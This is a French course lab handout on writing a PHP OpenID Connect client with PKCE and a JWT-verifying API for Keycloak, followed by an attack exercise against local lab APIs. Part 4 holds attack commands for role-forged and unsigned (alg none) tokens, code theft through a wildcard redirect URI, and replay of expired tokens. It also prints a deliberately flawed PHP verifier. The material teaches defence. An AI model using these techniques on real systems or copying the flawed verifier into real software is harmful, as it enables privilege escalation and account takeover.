@@ -1,0 +1,560 @@
+= Séance 4 — Sécuriser sa propre application
+:author: Timothée Robert
+:toc: left
+:toc-title: Sommaire
+:icons: font
+:source-highlighter: highlightjs
+
+**Contexte.** Jusqu'ici, les applications reliées à Keycloak — Grafana, Gitea — savaient déjà parler OpenID Connect : il suffisait de les régler. Aujourd'hui, l'application est **la vôtre**. Vous écrivez en PHP le client qui délègue sa connexion à Keycloak, puis l'API qui vérifie les jetons avant d'agir. Et, pour finir, vous changez de camp : vous attaquez ce que vous venez de construire.
+
+toc::[]
+
+**Objectif cyber (DICP).** L'**Intégrité** : un jeton ne doit pas pouvoir être modifié sans que cela se voie. La **Confidentialité** : un code ou un jeton volé ne doit pas ouvrir de porte. Références OWASP : _A01 – Contrôles d'accès défaillants_, _A02 – Défaillances cryptographiques_, _A07 – Défaillances d'identification et d'authentification_.
+
+**Objectif épreuve.** Écrire une méthode à partir de sa spécification, lire et critiquer un code que l'on n'a pas écrit en citant les lignes, justifier un contrôle par l'attaque qu'il empêche.
+
+**Livrable de la séance.** Le fichier `+compte-rendu.md+` complété (questions Q1 à Q24), vos classes `+ClientOidc+` et `+VerificateurJeton+`, le **rapport d'attaque** de la partie 4, et la sortie de `+verifier-seance-4.sh+`.
+
+**Point de départ.** Votre environnement de la séance 3. S'il n'est pas terminé ou si votre poste a changé :
+
+[source,bash]
+----
+bash outils/charger-depart.sh depart-seance-4
+----
+
+Démarrez ensuite l'application et son API, depuis le dossier `+environnement+` :
+
+[source,bash]
+----
+docker compose --profile seance4 up -d
+----
+
+[cols="2,4,3", options="header"]
+|===
+| Adresse
+| Ce qui s'y trouve
+| Dossier
+
+| http://localhost:8000
+| l'application _Parc_ : le **client** OpenID Connect
+| `+seance-4-app-oidc/app-php/+`
+
+| http://localhost:8001
+| l'**API** du parc, qui vérifie les jetons
+| `+seance-4-app-oidc/api/+`
+
+| http://localhost:8002
+| une API **volontairement vulnérable**, cible de la partie 4
+| `+seance-4-app-oidc/demos-vulnerables/+`
+|===
+
+[NOTE]
+.Vous modifiez un fichier, vous rechargez la page
+====
+Les dossiers sont partagés avec les conteneurs : aucun redémarrage n'est nécessaire.
+====
+
+== Qui parle à qui
+
+[source,text]
+----
+                    ┌────────────────────┐   jeton d'accès   ┌─────────────────┐
+   Navigateur ────► │  Application Parc  │ ────────────────► │   API du parc   │
+       │            │  (client OIDC)     │                   │ vérifie le jeton│
+       │            └────────────────────┘                   └─────────────────┘
+       │                 ▲       │ code → jetons                      │
+       │                 │       ▼                                    │ clé publique
+       │            ┌────────────────────┐                            │
+       └──────────► │      Keycloak      │ ◄──────────────────────────┘
+        connexion   └────────────────────┘
+----
+
+L'application ne connaît **aucun mot de passe** : elle envoie l'utilisateur chez Keycloak. L'API ne connaît **aucun utilisateur** : elle ne se fie qu'au jeton qu'on lui présente — à condition de l'avoir vérifié.
+
+== Partie 1 — Déclarer l'application, lire son code (20 min)
+
+=== Le client `+parc+`
+
+Console Keycloak, realm `+sio2+` : menu **Clients**, **Create client**.
+
+[cols="1,6", options="header"]
+|===
+| Écran
+| Réglage
+
+| General settings
+| **Client ID** : `+parc+` — puis **Next**
+
+| Capability config
+| **Client authentication** : laissez sur _Off_ ; **Standard flow** coché ; **Require PKCE** : _On_ (la méthode _S256_ s'affiche) — puis **Next**
+
+| Login settings
+| **Valid redirect URIs** : `+http://localhost:8000/retour.php+`
+
+|
+| **Valid post logout redirect URIs** : `+http://localhost:8000/+` — puis **Save**
+|===
+
+**Q1.** Les clients `+labo+` et `+grafana+` étaient **confidentiels** : ils avaient un secret. `+parc+` est **public** : il n'en a pas. Pour quels genres d'applications est-il impossible de garder un secret ? Qu'est-ce qui, dans le parcours de la séance 1, n'est alors plus protégé ?
+
+=== Le code fourni
+
+L'application est écrite ; il lui manque quatre méthodes, que vous écrirez en partie 2.
+
+[cols="2,4", options="header"]
+|===
+| Fichier de `+app-php/+`
+| Rôle
+
+| `+public/index.php+`
+| accueil : dit si l'on est connecté
+
+| `+public/connexion.php+`
+| envoie le navigateur chez Keycloak
+
+| `+public/retour.php+`
+| reçoit le code, obtient les jetons, ouvre la session
+
+| `+public/serveurs.php+`
+| appelle l'API avec le jeton d'accès
+
+| `+public/jeton.php+`
+| page de laboratoire : montre le jeton d'accès
+
+| `+public/deconnexion.php+`
+| ferme la session ici, puis chez Keycloak
+
+| `+src/ClientOidc.php+`
+| **à compléter** : le dialogue avec Keycloak
+
+| `+src/+` (autres fichiers)
+| fournis : réglages, encodage, requêtes HTTP, habillage
+|===
+
+Lisez `+public/connexion.php+` et `+public/retour.php+`.
+
+**Q2.** Quelles **deux** valeurs `+connexion.php+` range-t-il dans la session avant d'envoyer le navigateur chez Keycloak ? Laquelle partira dans l'adresse, telle quelle ? Laquelle n'y figurera que sous une forme transformée ?
+
+**Q3.** Dans `+retour.php+`, ces deux valeurs sont retirées de la session **avant** tout contrôle. Pourquoi ?
+
+Ouvrez http://localhost:8000 et cliquez sur **Se connecter** : PHP répond `+À écrire : ClientOidc::defiPkce()+`. C'est attendu.
+
+== Partie 2 — Écrire le client OpenID Connect (50 min)
+
+=== PKCE : prouver que l'on est bien celui qui a demandé
+
+Un client public n'a pas de secret pour protéger l'échange du code. **PKCE** (_Proof Key for Code Exchange_) le remplace par un secret **à usage unique**, inventé à chaque connexion.
+
+[source,text]
+----
+   AU DÉPART    l'application invente un VÉRIFICATEUR, qu'elle garde en session
+                elle en calcule le DÉFI :  défi = base64url( SHA-256( vérificateur ) )
+                elle envoie le DÉFI à Keycloak, dans l'adresse
+
+   AU RETOUR    l'application présente le code ET le VÉRIFICATEUR
+                Keycloak recalcule SHA-256( vérificateur ) et le compare au défi reçu
+                s'ils ne correspondent pas : pas de jetons
+----
+
+Les quatre méthodes sont dans `+app-php/src/ClientOidc.php+`. Chacune porte un commentaire `+À ÉCRIRE+` qui en donne les étapes. Testez au fur et à mesure, depuis le dossier `+environnement+` :
+
+[source,bash]
+----
+docker compose run --rm appli php tests/tester.php
+----
+
+=== Étape 1 — `+defiPkce()+`
+
+Deux fonctions suffisent : `+hash()+` et `+Base64Url::encoder()+`.
+
+**Q4.** `+hash('sha256', $verificateur)+` renvoie 64 caractères hexadécimaux. Quel troisième argument faut-il lui donner, et pourquoi ? Où avez-vous déjà rencontré ce piège ?
+
+**Q5.** Le défi voyage dans l'adresse, à la vue de tous (historique, journaux). Pourquoi celui qui le lit ne peut-il pas en déduire le vérificateur ?
+
+=== Étape 2 — `+adresseAutorisation()+`
+
+**Q6.** Comparez l'adresse que vous construisez à celle que vous colliez à la main en séance 1. Quels paramètres sont nouveaux ? Pourquoi passer par `+http_build_query()+` plutôt qu'assembler l'adresse par concaténation ?
+
+=== Étape 3 — `+etatValide()+`
+
+L'état (_state_) est une valeur aléatoire que Keycloak nous rend telle quelle. S'il ne revient pas à l'identique, la réponse ne fait pas suite à une demande partie de ce navigateur. Un opérateur ternaire suffit :
+
+[source,php]
+----
+return (condition) ? valeur_si_vrai : valeur_si_faux;
+----
+
+**Q7.** Pourquoi comparer avec `+hash_equals()+` plutôt qu'avec `+===+` ?
+
+=== Étape 4 — `+echangerCode()+`
+
+C'est l'appel direct à Keycloak que vous faisiez avec `+curl+` en séance 1.
+
+**Q8.** En séance 1, la commande portait un champ `+client_secret+`. Par quel champ est-il remplacé ici ? Quelle différence y a-t-il entre ces deux secrets ?
+
+=== Premier essai
+
+Quand les dix tests sont justes, ouvrez http://localhost:8000 dans une fenêtre de navigation privée et connectez-vous avec **bob**.
+
+**Q9.** Au moment où la page de Keycloak s'affiche, relevez dans la barre d'adresse les paramètres `+state+`, `+code_challenge+` et `+code_challenge_method+`. Le vérificateur y figure-t-il ? Où est-il ?
+
+Ouvrez la page **Laboratoire**.
+
+**Q10.** Quels rôles porte le jeton de bob ? Dans combien de temps expire-t-il ? L'application a lu ce contenu **sans vérifier la signature** (classe `+Jeton+`) : pourquoi est-ce acceptable ici, et à quelle condition ?
+
+**Q11.** Dans `+retour.php+`, juste après l'obtention des jetons, on lit `+session_regenerate_id(true)+`. Contre quelle attaque cette ligne protège-t-elle ?
+
+Cliquez sur **Se déconnecter**, puis de nouveau sur **Se connecter**.
+
+**Q12.** Keycloak vous redemande-t-il le mot de passe ? Lisez `+public/deconnexion.php+` : quelles **deux** sessions ferme-t-il ? Que se passerait-il s'il ne fermait que la première (séance 3) ?
+
+== Partie 3 — L'API vérifie le jeton (45 min)
+
+Connecté avec bob, ouvrez la page **Serveurs** : l'API répond `+HTTP 501 : À écrire : VerificateurJeton::verifier()+`. Elle reçoit bien le jeton ; elle ne sait pas encore le vérifier.
+
+=== Une signature, deux clés
+
+Keycloak signe chaque jeton avec sa clé **privée**, qu'il ne communique à personne. Il publie la clé **publique** correspondante :
+
+[source,bash]
+----
+curl -s http://keycloak.localhost:8080/realms/sio2
+----
+
+Avec la clé publique, on **vérifie** une signature ; on ne peut pas en **produire**. C'est le `+openssl_verify()+` de première année, appliqué au texte `+en-tête.contenu+` du jeton.
+
+**Q13.** Tout le monde peut lire cette clé publique. Est-ce un problème ? Que faudrait-il voler pour fabriquer un jeton accepté par l'API ?
+
+=== Six contrôles
+
+Écrivez `+verifier()+` et `+aLeRole()+` dans `+api/src/VerificateurJeton.php+`.
+
+[cols="3,3", options="header"]
+|===
+| Contrôle
+| Ce qu'il arrête
+
+| 1. trois parties séparées par des points
+| un texte qui n'est pas un jeton
+
+| 2. l'en-tête annonce `+RS256+`, et rien d'autre
+| un jeton qui se déclare « non signé »
+
+| 3. la signature est juste
+| un contenu modifié, ou un jeton fabriqué
+
+| 4. `+exp+` est dans le futur
+| un jeton authentique, mais périmé
+
+| 5. `+iss+` est notre realm
+| un jeton d'un autre realm
+
+| 6. `+azp+` est notre application
+| un jeton émis pour une autre application
+|===
+
+[source,bash]
+----
+docker compose run --rm api php tests/tester.php
+----
+
+Le test fabrique sa propre paire de clés et signe ses propres jetons : il joue le rôle de Keycloak, et n'a besoin d'aucun réseau.
+
+**Q14.** Pourquoi le contrôle 3 doit-il venir **avant** les contrôles 4, 5 et 6 ? Que vaudrait la date d'expiration d'un jeton dont on n'a pas vérifié la signature ?
+
+**Q15.** `+openssl_verify()+` renvoie `+1+` si la signature est juste, `+0+` si elle est fausse, `+-1+` en cas d'erreur. Un collègue écrit `+if ($verdict === 0) { refuser }+`. Quel cas laisse-t-il passer ? Écrivez la condition correcte.
+
+=== Essai
+
+Rechargez la page **Serveurs**, puis cliquez sur **Redémarrer**.
+
+**Q16.** Que répond l'API à bob pour la liste ? Pour le redémarrage ? Expliquez la différence entre les codes **401** et **403** avec les mots de la séance 1 (authentification, autorisation).
+
+Déconnectez bob et connectez **alice**. Elle porte le rôle `+administrateur+` : Keycloak lui réclame son second facteur — votre téléphone, ou votre générateur TOTP de la séance 2. Cliquez sur **Redémarrer**.
+
+**Q17.** Le bouton **Redémarrer** s'affiche pour bob comme pour alice. Est-ce une faille ? Où le droit de redémarrer est-il réellement contrôlé ? Que vaudrait une protection qui se contenterait de masquer le bouton ?
+
+L'API tient un journal :
+
+[source,bash]
+----
+docker logs kc_api
+----
+
+**Q18.** Retrouvez-y le refus opposé à bob et le redémarrage demandé par alice. Qu'est-ce que l'API consigne ? Qu'est-ce qu'elle ne consigne surtout pas, et pourquoi (séance 2 du bloc 3) ?
+
+**Q19.** En séances 7 et 8 du bloc 3, l'API reconnaissait l'appelant à sa **clé d'API** (en-tête `+X-API-KEY+`). Complétez.
+
+[cols="3,1,1", options="header"]
+|===
+|
+| Clé d'API
+| Jeton d'accès
+
+| Durée de vie
+|
+|
+
+| Ce que l'API doit consulter pour la vérifier
+|
+|
+
+| Ce qu'elle apprend sur l'appelant
+|
+|
+
+| Comment la révoquer
+|
+|
+|===
+
+== Partie 4 — Attaquer (45 min)
+
+Vous attaquez maintenant vos propres défenses. Pour chaque attaque, complétez une ligne du **rapport d'attaque** :
+
+[cols="2,1,2,3", options="header"]
+|===
+| Attaque
+| Faille visée
+| Preuve (ce que vous avez obtenu)
+| Correctif (le contrôle qui l'arrête)
+
+| 1. rôle ajouté
+|
+|
+|
+
+| 2. jeton sans signature
+|
+|
+|
+
+| 3. état absent
+|
+|
+|
+
+| 4. code intercepté
+|
+|
+|
+
+| 5. adresse de retour permissive
+|
+|
+|
+
+| 6. jeton expiré
+|
+|
+|
+|===
+
+Deux API sont à votre disposition : **la vôtre** (port 8001), qui doit résister, et l'**API naïve** (port 8002), écrite par un développeur pressé.
+
+[NOTE]
+.Ces techniques ne s'emploient que sur vos propres machines de TP
+====
+Essayer un jeton modifié sur un système dont vous n'êtes pas responsable est un délit (article 323-1 du Code pénal).
+====
+
+Connectez **bob** à l'application et copiez son jeton depuis la page **Laboratoire**. Dans Git Bash, depuis le dossier `+environnement+` :
+
+[source,bash]
+----
+JETON="collez-ici-le-jeton"
+
+curl -s -i http://localhost:8001/serveurs -H "Authorization: Bearer $JETON"
+curl -s -i -X POST http://localhost:8001/serveurs/2/redemarrage -H "Authorization: Bearer $JETON"
+----
+
+Notez l'heure : **gardez ce jeton**, il resservira pour l'attaque 6.
+
+=== Attaque 1 — S'ajouter un rôle
+
+bob n'est pas administrateur. Qu'à cela ne tienne : un jeton se lit et se réécrit sans aucun secret (séance 1). L'outil `+attaques/forger-jeton.php+` le fait pour vous — lisez-le, il est court.
+
+[source,bash]
+----
+FAUX=$(docker compose run --rm -T attaques php forger-jeton.php "$JETON" --role administrateur)
+
+curl -s -i -X POST http://localhost:8001/serveurs/2/redemarrage -H "Authorization: Bearer $FAUX"
+curl -s -i -X POST http://localhost:8002/serveurs/2/redemarrage -H "Authorization: Bearer $FAUX"
+----
+
+**Q20.** Que répondent les deux API ? L'outil a-t-il eu besoin d'un secret pour modifier le jeton ? Qu'est-ce qu'il n'a pas pu refaire ?
+
+=== Attaque 2 — Se passer de signature
+
+Puisque la signature gêne, déclarons qu'il n'y en a pas : l'en-tête d'un jeton annonce lui-même son algorithme, et la norme prévoit la valeur `+none+`.
+
+[source,bash]
+----
+FAUX=$(docker compose run --rm -T attaques php forger-jeton.php "$JETON" --role administrateur --sans-signature)
+
+curl -s -i -X POST http://localhost:8001/serveurs/2/redemarrage -H "Authorization: Bearer $FAUX"
+curl -s -i -X POST http://localhost:8002/serveurs/2/redemarrage -H "Authorization: Bearer $FAUX"
+----
+
+**Q21.** Que vient d'obtenir bob sur l'API naïve ? Voici sa vérification (`+demos-vulnerables/api-naive.php+`). Relevez **trois** défauts : pour chacun, le numéro de ligne, ce qu'il permet, la correction.
+
+[source,php]
+----
+1.   function verifierNaivement(string $jeton, string $clePublique): ?array
+2.   {
+3.       $parties = explode('.', $jeton);
+4.       if (count($parties) !== 3) {
+5.           return null;
+6.       }
+7.
+8.       $enTete = json_decode(Base64Url::decoder($parties[0]), true);
+9.       $contenu = json_decode(Base64Url::decoder($parties[1]), true);
+10.
+11.      if ($enTete['alg'] === 'RS256') {
+12.          $signature = Base64Url::decoder($parties[2]);
+13.          $verdict = openssl_verify($parties[0] . '.' . $parties[1], $signature, $clePublique, OPENSSL_ALGO_SHA256);
+14.          if ($verdict === 0) {
+15.              return null;
+16.          }
+17.      }
+18.
+19.      return $contenu;
+20.  }
+----
+
+=== Attaque 3 — Revenir sans état
+
+Dans le navigateur, ouvrez directement :
+
+[source,text]
+----
+http://localhost:8000/retour.php?code=un-code-quelconque
+----
+
+**Q22.** Que répond l'application ? Imaginez qu'elle ne fasse pas ce contrôle. Un attaquant se connecte chez Keycloak avec **son propre** compte, garde le code sans l'utiliser, et fait ouvrir à sa victime un lien `+retour.php?code=…+` portant ce code. Sous quel compte la victime se retrouve-t-elle connectée ? Que risque-t-elle en y saisissant des informations ?
+
+=== Attaque 4 — Intercepter un code
+
+Un code d'autorisation passe par le navigateur : il peut traîner dans un historique ou un journal. Jouez celui qui en a récupéré un. Collez cette adresse dans le navigateur, en une seule ligne, et connectez-vous avec bob si Keycloak le demande :
+
+[source,text]
+----
+http://keycloak.localhost:8080/realms/sio2/protocol/openid-connect/auth?client_id=parc&response_type=code&scope=openid&redirect_uri=http://localhost:8000/retour.php&state=etat-du-voleur&code_challenge=E9Melhoa2OwvFrEMTJguCHaoeK1t8URWbuGJSstw-cM&code_challenge_method=S256
+----
+
+L'application refuse (l'état lui est inconnu), mais le code est dans la barre d'adresse. Tentez de l'échanger, dans la minute :
+
+[source,bash]
+----
+CODE="collez-ici-le-code"
+
+curl -s -X POST http://keycloak.localhost:8080/realms/sio2/protocol/openid-connect/token \
+  -d grant_type=authorization_code \
+  -d code="$CODE" \
+  -d redirect_uri=http://localhost:8000/retour.php \
+  -d client_id=parc
+----
+
+**Q23.** Que répond Keycloak ? Le client `+parc+` n'a pourtant aucun secret : qu'est-ce qui a manqué au voleur ? Où cette valeur se trouve-t-elle, lors d'une connexion normale ?
+
+=== Attaque 5 — Une adresse de retour trop accueillante
+
+Un administrateur pressé, lassé de déclarer chaque adresse, autorise tout. Console Keycloak, client `+parc+`, **Valid redirect URIs** : remplacez l'adresse par `+*+`, puis **Save**.
+
+Collez ce lien — celui qu'un attaquant enverrait à bob par courriel — dans une fenêtre privée, et connectez-vous avec bob :
+
+[source,text]
+----
+http://keycloak.localhost:8080/realms/sio2/protocol/openid-connect/auth?client_id=parc&response_type=code&scope=openid&redirect_uri=http://localhost:9999/voleur&state=etat-du-voleur&code_challenge=E9Melhoa2OwvFrEMTJguCHaoeK1t8URWbuGJSstw-cM&code_challenge_method=S256
+----
+
+La page de connexion est bien celle de Keycloak ; bob n'a aucune raison de se méfier. Regardez où il arrive ensuite. Puis terminez le vol : le défi de ce lien est celui de l'exemple public de la norme, dont le vérificateur est connu.
+
+[source,bash]
+----
+CODE="collez-ici-le-code"
+
+curl -s -X POST http://keycloak.localhost:8080/realms/sio2/protocol/openid-connect/token \
+  -d grant_type=authorization_code \
+  -d code="$CODE" \
+  -d redirect_uri=http://localhost:9999/voleur \
+  -d client_id=parc \
+  -d code_verifier=dBjftJeZ4CVP-mB92K27uhbUJU1p1r_wW1gFWFOEjXk
+----
+
+**Q24.** À qui le code de bob a-t-il été livré ? Qu'obtient l'attaquant ? PKCE était pourtant exigé : pourquoi n'a-t-il rien empêché ici ?
+
+**Corrigez** : remettez `+http://localhost:8000/retour.php+` dans **Valid redirect URIs**, **Save**, puis rejouez le lien. Notez la réponse de Keycloak dans votre rapport.
+
+=== Attaque 6 — Rejouer un vieux jeton
+
+Votre jeton du début de partie a maintenant plus de cinq minutes (la page **Laboratoire** vous dit s'il a expiré ; sinon, patientez).
+
+[source,bash]
+----
+curl -s -i http://localhost:8001/serveurs -H "Authorization: Bearer $JETON"
+curl -s -i http://localhost:8002/serveurs -H "Authorization: Bearer $JETON"
+----
+
+Complétez la dernière ligne du rapport : quelle ligne manque à l'API naïve ?
+
+[NOTE]
+.Pour aller plus loin
+====
+Obtenez un jeton pour bob avec le client `+labo+` (parcours à la main de la séance 1) et présentez-le aux deux API. Ce jeton est authentique, signé par Keycloak, non expiré. Laquelle l'accepte ? Quel contrôle l'arrête dans l'autre ?
+====
+
+=== Vérifier
+
+Depuis le dossier du TP :
+
+[source,bash]
+----
+bash outils/verifier-seance-4.sh
+----
+
+== Bilan des quatre séances (10 min)
+
+[cols="1,4,3", options="header"]
+|===
+| Séance
+| Ce que vous savez faire
+| La question à se poser
+
+| 1
+| déléguer la connexion d'une application ; lire un jeton
+| qui est le client, qui est le fournisseur ?
+
+| 2
+| durcir l'authentification ; écrire un générateur TOTP
+| quel risque accepte-t-on, pour qui ?
+
+| 3
+| fédérer, attribuer des rôles, journaliser, révoquer
+| combien de sessions, et qui est prévenu ?
+
+| 4
+| écrire un client et une API qui vérifie ses jetons
+| ce contrôle arrête quelle attaque ?
+|===
+
+== Ce qu'il faut retenir
+
+* Un client **public** n'a pas de secret. **PKCE** le remplace : un vérificateur inventé à chaque connexion, dont seul le défi (son empreinte) voyage.
+* L'**état** (_state_) lie la réponse de Keycloak à la demande partie de ce navigateur. Sans lui, on peut faire ouvrir à quelqu'un une session qu'il n'a pas demandée.
+* L'adresse de retour se déclare **exactement**. Un joker livre le code à qui fabrique un lien — et PKCE n'y change rien.
+* Un jeton se lit et se réécrit sans secret. Seule la **signature** le protège, et seulement si on la vérifie : avec la clé publique, en **imposant** l'algorithme.
+* Une signature juste ne suffit pas : il faut encore l'expiration, l'émetteur et le destinataire.
+* L'interface n'est pas une protection. C'est l'API qui décide : **401** si elle ne sait pas qui appelle, **403** si elle le sait et refuse.
+* Un contrôle se justifie par **l'attaque qu'il arrête**.
+
+== Pour l'évaluation
+
+Cette séance n'a pas d'évaluation propre : elle entre dans l'évaluation globale. Vous devez savoir :
+
+* dérouler le parcours _authorization code_ avec PKCE, et dire quelle valeur voyage où ;
+* écrire ou corriger une méthode de vérification de jeton, en citant les lignes ;
+* associer à chaque contrôle l'attaque qu'il empêche ;
+* distinguer les codes 401 et 403 ;
+* critiquer la configuration d'un client (secret, PKCE, adresses de retour) ;
+* comparer une clé d'API et un jeton d'accès.
